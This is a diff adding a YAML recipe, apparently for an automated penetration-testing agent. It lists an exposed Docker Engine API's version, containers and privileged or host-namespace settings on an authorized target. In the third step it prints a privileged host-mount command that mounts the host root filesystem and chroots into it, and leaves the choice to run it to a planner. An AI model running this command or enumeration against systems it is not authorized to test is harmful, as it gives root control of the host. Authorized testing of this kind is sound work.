@@ -1,0 +1,58 @@
+id: docker-api-privileged
+match:
+  goal_type: [exploit, enum]
+  asset_type: [service, ip]
+  prior_state:
+    - target-authorization-confirmed
+notes: "Read-only Docker Engine API posture check on authorized {host}:{port}: the docker client reads version, info and the running containers, then inspects the containers already present for privileged mode, host binds and host PID/network modes. The privileged host-mount command is printed as an explicit plan and handed off, never executed silently; the recipe changes no container state. Missing docker skips cleanly."
+noise: 5
+entry: none
+produces: [foothold]
+reversible: true
+steps:
+  - tool: bash
+    transport: proxy
+    params:
+      command: |
+        command -v docker >/dev/null 2>&1 || { echo "skip=docker-api-privileged missing=docker"; exit 0; }
+        echo "guard=docker-api-privileged tools=docker"
+    needs_llm: false
+    timeout_seconds: 10
+    continue_on_error: false
+  - tool: bash
+    transport: proxy
+    params:
+      command: |
+        command -v docker >/dev/null 2>&1 || { echo "skip=docker-api-privileged missing=docker"; exit 0; }
+        export DOCKER_HOST="tcp://{host}:{port}"
+        timeout 30 docker version 2>&1 | sed -n '1,30p' || true
+        timeout 30 docker info 2>&1 | grep -E 'Server Version|Operating System|Docker Root Dir|Security Options' | head -10 || true
+        timeout 30 docker ps --format '{{.ID}} {{.Image}} {{.Names}}' 2>&1 | head -20 || true
+    needs_llm: false
+    timeout_seconds: 110
+    continue_on_error: true
+  - tool: bash
+    transport: proxy
+    params:
+      command: |
+        command -v docker >/dev/null 2>&1 || { echo "skip=docker-api-privileged missing=docker"; exit 0; }
+        export DOCKER_HOST="tcp://{host}:{port}"
+        ids=$(timeout 30 docker ps -q 2>/dev/null | head -20)
+        if [ -n "$ids" ]; then
+          timeout 30 docker inspect $ids 2>/dev/null \
+            | grep -E '"Privileged": true|"PidMode": "host"|"NetworkMode": "host"|"/[^"]*":' \
+            | head -40 || true
+        fi
+        echo "docker_state_change=none"
+        echo "planned_privileged_host_mount=docker -H tcp://{host}:{port} run --rm --privileged -v /:/host --entrypoint /bin/sh alpine -c 'chroot /host id'"
+        echo "state_change=not-executed requires-planner-handoff"
+    needs_llm: false
+    timeout_seconds: 80
+    continue_on_error: true
+  - tool: bash
+    params:
+      handoff: planner
+      objective: 'Decide whether to run the recorded privileged host-mount command against {host}:{port}. That command is state-changing: it starts a container and exposes the host root filesystem, so record it together with its inverse (stop and remove the container) before execution.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
